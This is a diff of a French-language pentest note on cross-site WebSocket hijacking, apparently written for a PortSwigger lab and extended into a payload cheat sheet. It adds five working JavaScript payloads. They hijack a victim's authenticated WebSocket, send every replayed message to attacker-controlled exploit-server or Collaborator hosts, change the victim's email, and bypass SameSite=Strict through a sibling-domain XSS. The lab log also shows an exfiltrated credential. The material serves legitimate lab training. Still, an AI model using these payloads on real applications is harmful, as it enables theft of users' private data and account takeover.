@@ -20,21 +20,95 @@ statut: fait
 - Vérifier qu'il contient uniquement `Cookie: session=...` comme marqueur d'identité : pas de jeton CSRF dans la query, pas de header custom, pas de valeur imprévisible.
 - Observer dans WebSockets history le trafic qui suit l'ouverture. Si le serveur rejoue des données sensibles (transcript, préférences, état privé) sur un message de contrôle type `READY`, c'est ce rejeu qu'on cible.
 
-## Payload template
+## Variantes et exploits
+
+Placeholders : `<LAB>` = `<lab-id>.web-security-academy.net`, `<EXPLOIT>` = `<exploit-id>.exploit-server.net`, `<COLLAB>` = sous-domaine Burp Collaborator.
+
+### WS-C1 - Exfil du rejeu (read-only, exploit server)
+Variante de référence du lab PortSwigger : la payload ouvre la WS cross-site, envoie `READY`, le serveur rejoue le transcript, chaque message part en GET vers l'exploit server.
+
+| Payload | Contexte | Signal attendu | Limites |
+| --- | --- | --- | --- |
+| `<script>` CSWSH, exfil via `fetch` vers `<EXPLOIT>` | cookie `SameSite=None` ou absent, pas de jeton handshake | lignes `GET /<CHEMIN>?msg=...` dans l'access log | `SameSite=Strict`, jeton CSRF dans query |
+
 ```html
+<!-- WS-C1 cswsh exfil minimal via exploit server -->
 <script>
-    var ws = new WebSocket('wss://<LAB-ID>.web-security-academy.net/chat');
-    ws.onopen = function() {
-        ws.send("READY");
-    };
-    ws.onmessage = function(event) {
-        fetch('https://<EXPLOIT-SERVER-ID>.exploit-server.net/exfil?msg=' + encodeURIComponent(event.data));
-    };
+  var ws = new WebSocket('wss://<LAB>/chat');
+  ws.onopen = () => ws.send('READY');
+  ws.onmessage = e => fetch('https://<EXPLOIT>/exfil?msg=' + encodeURIComponent(e.data));
 </script>
 ```
-- Remplacer les deux placeholders par les hosts de ta session.
-- Variante sans exploit server : remplacer le `fetch(...)` par un `fetch('https://<COLLAB-ID>.oastify.com', {method:'POST', body:event.data})` pour un Burp Collaborator.
-- Chaque message serveur devient une requête sortante indépendante, donc les messages multi-partie sont capturés séparément sans concaténation côté client.
+
+### WS-C2 - Exfil via Burp Collaborator
+Variante sans exploit server, pour les cas où la pose d'un fichier HTML n'est pas disponible. Le Collaborator capte les requêtes HTTP, le body ou le sous-domaine porte la donnée.
+
+| Payload | Contexte | Signal attendu | Limites |
+| --- | --- | --- | --- |
+| `fetch(<COLLAB>)` en POST avec le message en body | Burp Pro et un relais pour servir la page attaquante | hits HTTP dans Burp Collaborator > Poll now | sans POST `no-cors`, mixed content ou CORS peuvent bloquer |
+
+```html
+<!-- WS-C2 cswsh exfil via collaborator -->
+<script>
+  var ws = new WebSocket('wss://<LAB>/chat');
+  ws.onopen = () => ws.send('READY');
+  ws.onmessage = e => fetch('https://<COLLAB>', {method:'POST', mode:'no-cors', body:e.data});
+</script>
+```
+
+### WS-C3 - Action au nom de la victime (write-side)
+Si l'application utilise des messages WS pour déclencher des actions sensibles (changement d'email, achat, poste administrateur), le CSWSH permet de les envoyer avec la session de la victime.
+
+| Payload | Contexte | Signal attendu | Limites |
+| --- | --- | --- | --- |
+| `ws.send(<ACTION>)` après open | action côté serveur réalisée via message WS, pas de confirmation out-of-band | effet observable sur le compte victime | si l'action demande un challenge supplémentaire (OTP, re-auth) |
+
+```html
+<!-- WS-C3 cswsh envoi d'action -->
+<script>
+  var ws = new WebSocket('wss://<LAB>/chat');
+  ws.onopen = () => {
+    ws.send(JSON.stringify({action:'update_email', email:'pwned@attacker-exploit.net'}));
+  };
+</script>
+```
+
+### WS-C4 - Lecture et action combinées
+Ouvre la WS, lit un identifiant ou un token renvoyé au handshake, puis renvoie une action qui en dépend.
+
+| Payload | Contexte | Signal attendu | Limites |
+| --- | --- | --- | --- |
+| state machine dans `onmessage` | serveur rejoue des infos sensibles avant d'accepter les actions | action réalisée + données exfiltrées en parallèle | si le serveur attend une séquence précise de messages client |
+
+```html
+<!-- WS-C4 cswsh lecture + action chainées -->
+<script>
+  var ws = new WebSocket('wss://<LAB>/chat');
+  var step = 0;
+  ws.onopen = () => ws.send('READY');
+  ws.onmessage = e => {
+    fetch('https://<EXPLOIT>/exfil?msg=' + encodeURIComponent(e.data));
+    if (step === 0 && e.data.includes('CONNECTED')) {
+      ws.send(JSON.stringify({action:'request_report'}));
+      step = 1;
+    }
+  };
+</script>
+```
+
+### WS-C5 - CSWSH avec SameSite=Strict contourné par sibling XSS
+Si le cookie est `SameSite=Strict` mais qu'une XSS existe sur un sous-domaine `<SIBLING>` (frère en eTLD+1), la WS depuis `<SIBLING>` est considérée same-site et le cookie suit. Détail : [[CSRF-bypass-samesite]] section CSRF-S3.
+
+| Payload | Contexte | Signal attendu | Limites |
+| --- | --- | --- | --- |
+| script injecté sur `<SIBLING>` via XSS | eTLD+1 partagé entre `<SIBLING>` et `<LAB>` | WS same-site, cookie envoyé | nécessite une XSS exploitable sur un sibling |
+
+```javascript
+// WS-C5 cswsh depuis sibling avec xss (ex: injecté via reflected XSS)
+var ws = new WebSocket('wss://<LAB>/chat');
+ws.onopen = () => ws.send('READY');
+ws.onmessage = e => fetch('https://<EXPLOIT>/log?msg=' + encodeURIComponent(e.data));
+```
 
 ## Impact
 - Lecture de données sensibles (transcripts, états privés) renvoyées automatiquement au handshake ou à un message de contrôle.
@@ -87,7 +161,7 @@ urlIsHttps=on&responseFile=%2Fexploit&responseHead=HTTP%2F1.1+200+OK%0A...&respo
 ```
 puis même payload avec `formAction=DELIVER_TO_VICTIM`.
 - Délai bot observé : ~2 min entre `DELIVER_TO_VICTIM` et l'arrivée des GET `/exfil?msg=...` (IP interne `10.0.3.112`).
-- Transcript exfiltré, ligne clé :
+- Transcript exfiltré, la ligne qui porte les creds :
 ```
 {"user":"Hal Pline","content":"No problem carlos, it&apos;s ya83cgmzv88q5c2y1fvl"}
 ```
@@ -98,3 +172,4 @@ puis même payload avec `formAction=DELIVER_TO_VICTIM`.
 - [[WebSockets-altering-handshake]]
 - [[CSRF]]
 - [[CSRF-bypass-samesite]]
+- [[Payloads-cheatsheet]] : références `WS-C*`.
